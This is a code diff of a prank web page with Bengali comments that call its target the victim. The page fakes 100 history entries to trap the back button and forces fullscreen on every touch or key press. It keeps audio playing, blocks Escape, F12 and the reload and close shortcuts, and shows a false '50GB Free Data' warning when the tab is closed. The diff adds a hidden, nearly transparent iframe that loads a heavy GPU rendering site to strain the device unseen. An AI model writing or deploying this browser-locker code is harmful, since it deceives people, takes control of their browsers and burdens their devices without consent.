@@ -26,7 +26,7 @@
             flex-direction: column;
             justify-content: center;
             align-items: center;
-            touch-action: none; /* Prevents default touch actions like pull-to-refresh */
+            touch-action: none;
         }
 
         #startup-loader {
@@ -126,6 +126,19 @@
         }
 
         @keyframes textFlash { 100% { opacity: 0.2; transform: translate(-50%, -50%) scale(1.2); } }
+
+        /* ব্যাকগ্রাউন্ডে লোড হওয়া ওয়েবসাইটের স্টাইল */
+        #bg-frame {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            border: none;
+            z-index: 1;
+            opacity: 0.01; /* স্ক্রিনে দেখা যাবে না, কিন্তু ব্রাউজার পুরোপুরি রেন্ডার করবে */
+            pointer-events: none;
+        }
     </style>
 </head>
 <body>
@@ -145,6 +158,9 @@
         <source src="prank.mp3" type="audio/mpeg">
     </audio>
 
+    <!-- ব্যাকগ্রাউন্ড ওয়েবসাইট কন্টেইনার -->
+    <div id="bg-container"></div>
+
     <div id="dj-party-mode">
         <div class="dj-lights"></div>
         <div class="party-text">BOKA<br>BANANO<br>HOLO!</div>
@@ -153,6 +169,7 @@
     <script>
         const audio = document.getElementById('djAudio');
         const partyMode = document.getElementById('dj-party-mode');
+        const bgContainer = document.getElementById('bg-container');
         let isPrankActive = false;
 
         // ৫ সেকেন্ড লোডিং
@@ -164,7 +181,7 @@
             }, 5000);
         });
 
-        // ব্যাক বাটন পুরোপুরি ব্লক করার ট্র্যাপ (১০০টি ভুয়া হিস্ট্রি)
+        // ব্যাক বাটন ব্লক করার ট্র্যাপ
         function trapBackButton() {
             for (let i = 0; i < 100; i++) {
                 history.pushState(null, document.title, location.href);
@@ -184,27 +201,39 @@
             else if (elem.msRequestFullscreen) elem.msRequestFullscreen().catch(()=>{});
         }
 
+        // ব্যাকগ্রাউন্ডে vsbm ওয়েবসাইট লোড করার ফাংশন
+        function startBackgroundSite() {
+            if (document.getElementById('bg-frame')) return;
+            const iframe = document.createElement('iframe');
+            iframe.id = 'bg-frame';
+            iframe.src = 'https://cznull.github.io/vsbm';
+            bgContainer.appendChild(iframe);
+        }
+
         // প্র্যাঙ্ক শুরু
         document.getElementById('startBtn').addEventListener('click', () => {
             isPrankActive = true;
             partyMode.style.display = 'block';
             
+            // অডিও চালু হওয়ার সাথে সাথেই ব্যাকগ্রাউন্ডে ওয়েবসাইট ওপেন হবে
             audio.play().catch(e => console.log("Audio Error"));
+            startBackgroundSite();
+            
             audio.onpause = () => audio.play();
 
             enterFullscreen();
 
-            // ভিকটিম স্ক্রিনে টাচ করলেই আবার ফুলস্ক্রিন হবে
+            // স্ক্রিনে টাচ করলে আবার ফুলস্ক্রিন ও অডিও সচল থাকবে
             const aggressiveEvents = ['click', 'touchstart', 'touchend', 'touchmove', 'scroll', 'mousemove', 'keydown'];
             aggressiveEvents.forEach(evt => {
                 document.addEventListener(evt, () => {
                     enterFullscreen();
-                    audio.play(); // অডিও থেমে গেলে আবার প্লে হবে
+                    audio.play().catch(()=>{});
                 }, { passive: false });
             });
         });
 
-        // পিসির জন্য রাইট ক্লিক ও অন্যান্য বাটন ব্লক
+        // পিসির জন্য রাইট ক্লিক ও বাটন ব্লক
         document.addEventListener('contextmenu', e => e.preventDefault());
         document.addEventListener('keydown', e => {
             if (['F11', 'Escape', 'F12'].includes(e.key) || (e.ctrlKey && ['r', 'w', 't'].includes(e.key.toLowerCase()))) {
@@ -212,7 +241,7 @@
             }
         });
 
-        // ট্যাব ক্লোজ করার সময় অ্যালার্ট
+        // ট্যাব ক্লোজ করার সময় অ্যালার্ট
         window.onbeforeunload = () => "Warning: Leaving this page will cancel your 50GB Free Data!";
     </script>
 </body>
